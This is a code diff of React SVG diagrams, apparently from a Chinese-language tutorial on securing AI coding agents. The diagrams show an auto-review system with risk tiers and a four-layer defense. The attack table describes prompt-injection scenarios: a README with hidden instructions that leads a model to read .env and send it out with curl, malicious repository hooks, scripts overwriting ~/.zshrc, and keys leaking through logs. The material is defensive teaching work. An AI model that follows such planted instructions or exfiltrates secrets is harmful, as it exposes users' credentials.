+      <text x="254" y="238" fill={danger} fontSize="9.3" fontWeight="700" fontFamily={FONT}>
+        数据外泄红线绝对不放
+      </text>
+
+      <rect x="36" y="268" width="400" height="76" rx="11" fill="var(--color-bg-nested)" />
+      <text x="48" y="288" fill="var(--color-text-primary)" fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        刹车机制：防止无人值守陷入反复被拒的死循环
+      </text>
+      <text x="48" y="308" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 连续拒绝 3 次或会话累计 20 次 → 交互退回人工，无头模式直接停止
+      </text>
+      <text x="48" y="327" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 审核接口报错或上下文太长 → 默认拒绝，绝不静默放行
+      </text>
+
+      {/* Right: DeepSeek Harness Auto Review */}
+      <rect x="468" y="66" width="432" height="292" rx="16" fill={dshSoft} />
+      <rect x="484" y="80" width="124" height="24" rx="12" fill="var(--color-bg-nested)" />
+      <text x="546" y="96" textAnchor="middle" fill={dsh} fontSize="10" fontWeight="800" fontFamily={FONT}>
+        DeepSeek Harness
+      </text>
+      <text x="618" y="96" fill="var(--color-text-primary)" fontSize="11" fontWeight="800" fontFamily={FONT}>
+        Auto Review：分清谁的话算数 + 三级风险
+      </text>
+
+      <rect x="484" y="116" width="400" height="54" rx="11" fill="var(--color-bg-nested)" />
+      <text x="496" y="136" fill={dsh} fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        1. 给每条历史记录分清权限高低
+      </text>
+      <text x="496" y="155" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        用户指令最高；压缩摘要和工具返回只算参考事实，不能冒充用户授权
+      </text>
+
+      <rect x="484" y="180" width="400" height="78" rx="11" fill="var(--color-bg-nested)" />
+      <text x="496" y="200" fill="var(--color-text-primary)" fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        2. 每次调用按实际后果分成低 / 中 / 高三级（含 PTC 子调用）
+      </text>
+      <text x="496" y="218" fill={ok} fontSize="9.3" fontWeight="700" fontFamily={FONT}>
+        • 低风险：本机读写、跑测试、清理本会话自己建的文件 → 放行
+      </text>
+      <text x="496" y="235" fill={warn} fontSize="9.3" fontWeight="700" fontFamily={FONT}>
+        • 中风险：删旧文件、强推分支、动线上环境 → 必须有明确授权
+      </text>
+      <text x="496" y="252" fill={danger} fontSize="9.3" fontWeight="700" fontFamily={FONT}>
+        • 高风险：向外传敏感数据或密钥 → 就算用户明说也直接拒绝
+      </text>
+
+      <rect x="484" y="268" width="400" height="76" rx="11" fill="var(--color-bg-nested)" />
+      <text x="496" y="288" fill="var(--color-text-primary)" fontSize="9.8" fontWeight="800" fontFamily={FONT}>
+        3. 被拒后的兜底处理
+      </text>
+      <text x="496" y="308" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 允许弹窗时（ask）转交人工复核；无人值守（never）直接拒绝
+      </text>
+      <text x="496" y="327" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+        • 审核请求失败或返回格式不对 → 一律按拒绝处理
+      </text>
+
+      {/* Bottom Note */}
+      <rect x="20" y="370" width="880" height="38" rx="12" fill="var(--color-bg-nested)" />
+      <text x="460" y="393" textAnchor="middle" fill="var(--color-text-secondary)" fontSize="10.2" fontWeight="600" fontFamily={FONT}>
+        记住定位：AI 自动审核是帮人省心的辅助闸，永远不能凌驾于禁止规则和操作系统沙箱之上
+      </text>
+    </svg>
+  );
+}
+
+/* ==========================================================================
+   9.6 Prompt Injection, Secret Protection & Four-Layer Defense (920 × 404)
+   ========================================================================== */
+export function PromptInjectionDefenseSvg() {
   const uid = useId().replace(/:/g, '');
   const accent = 'var(--color-accent)';
   const accentSoft = 'var(--color-accent-soft)';
@@ -779,158 +908,143 @@ export function DefenseInDepthSvg() {
   const dshSoft = 'var(--color-brand-deepseek-soft)';
   const muted = 'var(--color-text-muted)';
 
-  const arrMuted = `p04-did-arr-${uid}`;
+  const arrMuted = `p04-s6-arr-${uid}`;
 
   const layers = [
     {
-      num: 'L1',
-      title: '进门信任准入',
-      desc: '陌生目录确认前禁用 Hook 与扩展',
+      num: '第 1 层',
+      title: '进门先控权限',
+      desc: '陌生仓库不自动启用脚本；禁止优先',
       color: accent,
       soft: accentSoft,
     },
     {
-      num: 'L2',
-      title: '最小权限与审批',
-      desc: '拒绝优先、敏感路径硬锁、高危问人',
+      num: '第 2 层',
+      title: '执行前查绕过',
+      desc: '语法解析、真实路径检查、先读后改',
       color: warn,
       soft: warnSoft,
     },
     {
-      num: 'L3',
-      title: 'OS 沙箱与禁网',
-      desc: '锁死项目区写入，默认禁网或限域名',
+      num: '第 3 层',
+      title: '沙箱关死边界',
+      desc: '只能写项目目录；默认禁网或走代理',
       color: dsh,
       soft: dshSoft,
     },
     {
-      num: 'L4',
-      title: '凭据隔离与脱敏',
-      desc: '密钥不进上下文，报错脱敏且留痕',
+      num: '第 4 层',
+      title: '密钥不进上下文',
+      desc: '宿主保管密钥、清洗子进程、报错打码',
       color: ok,
       soft: okSoft,
     },
   ];
 
-  const threats = [
+  const attacks = [
     {
-      y: 162,
-      tag: '场景 01',
-      title: '刚克隆一个陌生开源项目就中招',
-      vector: '项目自带恶意 Hook 或试图篡改 .git/hooks',
-      blockedAt: 'L1 + L2 拦住',
-      detail: '首次进入陌生目录先确认信任，确认前不加载仓库脚本；.git/ 写操作被红线挡下',
-      toneColor: accent,
-      toneSoft: accentSoft,
+      name: '① 克隆陌生仓库自带恶意脚本',
+      desc: '仓库里的 Hook / .mcp.json 试图自动运行',
+      stoppedAt: 0,
+      result: '第 1 层拦住：未确认信任前禁用项目级 Hook 和 MCP，不自动加载仓库放行规则',
     },
     {
-      y: 236,
-      tag: '场景 02',
-      title: '白名单命令被拼接或脚本越界',
-      vector: '利用环境变量、管道或测试脚本修改系统配置',
-      blockedAt: 'L2 + L3 拦住',
-      detail: '危险环境变量不自动放行；即便脚本启动，OS 沙箱也在内核层拒绝越界写入',
-      toneColor: dsh,
-      toneSoft: dshSoft,
+      name: '② README 里藏恶意指令偷密钥',
+      desc: '诱导模型读 .env 再用 curl 发到外部网址',
+      stoppedAt: 2,
+      result: '多层联手拦住：tool_result 隔离 + 自动审核拦外泄 + 沙箱禁网发不出去',
     },
     {
-      y: 310,
-      tag: '场景 03',
-      title: '读 README / 网页遭间接提示注入',
-      vector: '隐藏恶意文字诱导 AI 读 .env 密钥并外发',
-      blockedAt: 'L3 + L4 拦住',
-      detail: '密钥由运行时隔离不入上下文且日志脱敏；默认禁网或域名白名单直接切断外发',
-      toneColor: ok,
-      toneSoft: okSoft,
+      name: '③ 测试脚本越界改系统启动文件',
+      desc: '放行 python/npm 后脚本内越界写 ~/.zshrc',
+      stoppedAt: 2,
+      result: '第 2+3 层拦住：敏感路径保护 + 操作系统内核直接拒绝越界写入',
+    },
+    {
+      name: '④ 报错日志或外部工具泄露 API Key',
+      desc: '异常堆栈打印密钥，或子进程继承环境变量',
+      stoppedAt: 3,
+      result: '第 4 层拦住：启动子进程前清掉密钥环境变量，报错信息和前端界面自动打码',
     },
   ];
 
   return (
     <svg
-      viewBox="0 0 920 388"
+      viewBox="0 0 920 404"
       className="h-auto w-full select-none"
       role="img"
-      aria-label="纵深防御四道防线与三类常见风险拦截图：展示信任准入、最小权限、OS 沙箱与凭据隔离如何层层兜底"
+      aria-label="四层纵深防御与典型攻击拦截示意图：展示权限控制、执行前检查、操作系统沙箱与密钥隔离如何层层兜底"
     >
       <defs>
-        <marker id={arrMuted} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5.5" markerHeight="5.5" orient="auto-start-reverse">
+        <marker id={arrMuted} viewBox="0 0 10 10" refX="8" refY="5" markerWidth="5" markerHeight="5" orient="auto-start-reverse">
           <path d="M 1 1 L 9 5 L 1 9 z" fill={muted} />
         </marker>
       </defs>
 
-      {/* Top Principle Banner */}
-      <rect x="20" y="12" width="880" height="36" rx="11" fill={dangerSoft} />
-      <text x="460" y="34" textAnchor="middle" fill={danger} fontSize="11.2" fontWeight="800" fontFamily={FONT}>
-        纵深防御底线：假设大模型某天会被外部文本带偏，靠模型之外的四道确定性保险层层兜底
-      </text>
-
-      {/* 4 Defense Layers Bar */}
-      {layers.map((l, idx) => {
+      {layers.map((layer, idx) => {
         const x = 20 + idx * 224;
         return (
-          <g key={l.num}>
-            <rect x={x} y="62" width="208" height="74" rx="14" fill="var(--color-bg-nested)" />
-            <rect x={x + 12} y="74" width="34" height="20" rx="10" fill={l.soft} />
-            <text x={x + 29} y="87.5" textAnchor="middle" fill={l.color} fontSize="9.5" fontWeight="800" fontFamily={MONO}>
-              {l.num}
+          <g key={layer.num}>
+            <rect x={x} y="14" width="208" height="82" rx="14" fill={layer.soft} />
+            <rect x={x + 12} y="26" width="46" height="22" rx="11" fill="var(--color-bg-nested)" />
+            <text x={x + 35} y="41" textAnchor="middle" fill={layer.color} fontSize="9.6" fontWeight="800" fontFamily={FONT}>
+              {layer.num}
             </text>
-            <text x={x + 54} y="88" fill="var(--color-text-primary)" fontSize="10.8" fontWeight="800" fontFamily={FONT}>
-              {l.title}
+            <text x={x + 66} y="41" fill="var(--color-text-primary)" fontSize="11" fontWeight="800" fontFamily={FONT}>
+              {layer.title}
             </text>
-            <text x={x + 12} y="114" fill="var(--color-text-secondary)" fontSize="9.3" fontFamily={FONT}>
-              {l.desc}
+            <text x={x + 12} y="68" fill="var(--color-text-secondary)" fontSize="9.4" fontFamily={FONT}>
+              {layer.desc}
+            </text>
+            <text x={x + 12} y="85" fill={layer.color} fontSize="8.8" fontWeight="700" fontFamily={FONT}>
+              前一层失守时，本层照样能拦住
+            </text>
+            {idx < layers.length - 1 && (
+              <line x1={x + 210} y1="55" x2={x + 222} y2="55" stroke={muted} strokeWidth="1.5" markerEnd={`url(#${arrMuted})`} />
+            )}
+          </g>
+        );
+      })}
+
+      {/* Attack Table */}
+      <rect x="20" y="110" width="880" height="236" rx="16" fill="var(--color-bg-nested)" />
+      <text x="38" y="136" fill="var(--color-text-primary)" fontSize="11" fontWeight="800" fontFamily={FONT}>
+        遇到这 4 类真实风险时，分别由哪一层拦住？
+      </text>
+      <text x="882" y="136" textAnchor="end" fill="var(--color-text-muted)" fontSize="9.5" fontFamily={FONT}>
+        不把全部安全押注在“AI 永远不会上当”这一道锁上
+      </text>
+
+      {attacks.map((atk, i) => {
+        const y = 150 + i * 47;
+        const targetLayer = layers[atk.stoppedAt];
+        return (
+          <g key={atk.name}>
+            <rect x="34" y={y} width="852" height="39" rx="10" fill="var(--color-bg-surface)" />
+            <rect x="44" y={y + 8} width="6" height="23" rx="3" fill={danger} />
+            <text x="60" y={y + 17} fill="var(--color-text-primary)" fontSize="10.2" fontWeight="800" fontFamily={FONT}>
+              {atk.name}
+            </text>
+            <text x="60" y={y + 32} fill="var(--color-text-muted)" fontSize="9" fontFamily={FONT}>
+              {atk.desc}
+            </text>
+
+            <rect x="326" y={y + 8} width="54" height="22" rx="11" fill={targetLayer.soft} />
+            <text x="353" y={y + 23} textAnchor="middle" fill={targetLayer.color} fontSize="9.4" fontWeight="800" fontFamily={FONT}>
+              {targetLayer.num}
+            </text>
+
+            <text x="392" y={y + 23} fill="var(--color-text-secondary)" fontSize="9.8" fontWeight="600" fontFamily={FONT}>
+              {atk.result}
             </text>
           </g>
         );
       })}
 
-      {/* 3 Attack Interception Rows */}
-      {threats.map((t) => (
-        <g key={t.tag}>
-          {/* Left: Threat Card */}
-          <rect x="20" y={t.y} width="320" height="62" rx="13" fill="var(--color-bg-nested)" />
-          <rect x="32" y={t.y + 11} width="52" height="19" rx="9.5" fill={dangerSoft} />
-          <text x="58" y={t.y + 24} textAnchor="middle" fill={danger} fontSize="9" fontWeight="800" fontFamily={FONT}>
-            {t.tag}
-          </text>
-          <text x="92" y={t.y + 24.5} fill="var(--color-text-primary)" fontSize="10.8" fontWeight="800" fontFamily={FONT}>
-            {t.title}
-          </text>
-          <text x="32" y={t.y + 47} fill="var(--color-text-muted)" fontSize="9.4" fontFamily={FONT}>
-            {t.vector}
-          </text>
-
-          {/* Connector */}
-          <line
-            x1="340"
-            y1={t.y + 31}
-            x2="370"
-            y2={t.y + 31}
-            stroke={muted}
-            strokeWidth="1.6"
-            markerEnd={`url(#${arrMuted})`}
-          />
-
-          {/* Right: Interception Defense Card */}
-          <rect x="376" y={t.y} width="524" height="62" rx="13" fill="var(--color-bg-nested)" />
-          <rect x="376" y={t.y} width="4.5" height="62" rx="2" fill={t.toneColor} />
-          <rect x="394" y={t.y + 11} width="96" height="20" rx="10" fill={t.toneSoft} />
-          <text
-            x="442"
-            y={t.y + 24.5}
-            textAnchor="middle"
-            fill={t.toneColor}
-            fontSize="9.4"
-            fontWeight="800"
-            fontFamily={FONT}
-          >
-            {t.blockedAt}
-          </text>
-          <text x="394" y={t.y + 48} fill="var(--color-text-secondary)" fontSize="10" fontWeight="600" fontFamily={FONT}>
-            {t.detail}
-          </text>
-        </g>
-      ))}
+      <rect x="20" y="358" width="880" height="34" rx="10" fill={dangerSoft} />
+      <text x="460" y="379" textAnchor="middle" fill={danger} fontSize="10.2" fontWeight="800" fontFamily={FONT}>
+        最关键的一句话：密钥绝不放进对话上下文和子进程环境，并且用沙箱切断“读到敏感文件 + 连上任意外网”的组合
+      </text>
     </svg>
   );
 }
